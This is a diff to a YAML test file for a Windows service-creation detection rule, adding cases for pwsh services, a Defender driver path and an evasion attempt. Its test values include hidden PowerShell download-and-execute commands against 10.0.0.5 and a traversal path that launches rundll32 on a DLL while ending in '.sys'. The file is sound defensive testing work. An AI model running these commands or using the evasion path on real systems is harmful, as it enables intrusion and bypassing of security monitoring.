@@ -17,11 +17,30 @@ mutations:
     ImagePath: powershell -nop -w hidden -c iex(iwr http://10.0.0.5/s)
   should_match: true
 - name: nine_letter_binary_is_benign
-  description: Impacket names are exactly 8 letters
+  description: the names Impacket makes up are exactly 8 letters; a program under any other name in the Windows folder is left to the shadow
   base: 3
   set:
     ImagePath: '%SystemRoot%\aBcDeFgHi.exe'
     ServiceName: Vendor
+  should_match: false
+- name: pwsh_service
+  description: PowerShell 7 runs the same script under another name
+  base: 4
+  set:
+    ImagePath: pwsh -nop -w hidden -c iex(iwr http://10.0.0.5/s)
+  should_match: true
+- name: command_line_fitted_to_the_driver_filter
+  description: the Defender filter reads two plain names, not a command line that ends in .sys
+  base: 4
+  set:
+    ImagePath: C:\ProgramData\Microsoft\Windows Defender\Definition Updates\x\../../../../../Windows/System32/rundll32.exe c:/perflogs/s.dll,Run .sys
+  should_match: true
+- name: defender_platform_driver_stays_quiet
+  description: a driver two folders below Defender's Platform folder
+  base: 4
+  set:
+    ImagePath: C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.24090.11-0\WdFilter.sys
+    ServiceName: WdFilter
   should_match: false
 accepted_rule_mutants:
 - id: "value:susp_name:ServiceName|startswith:PSEXESVC"
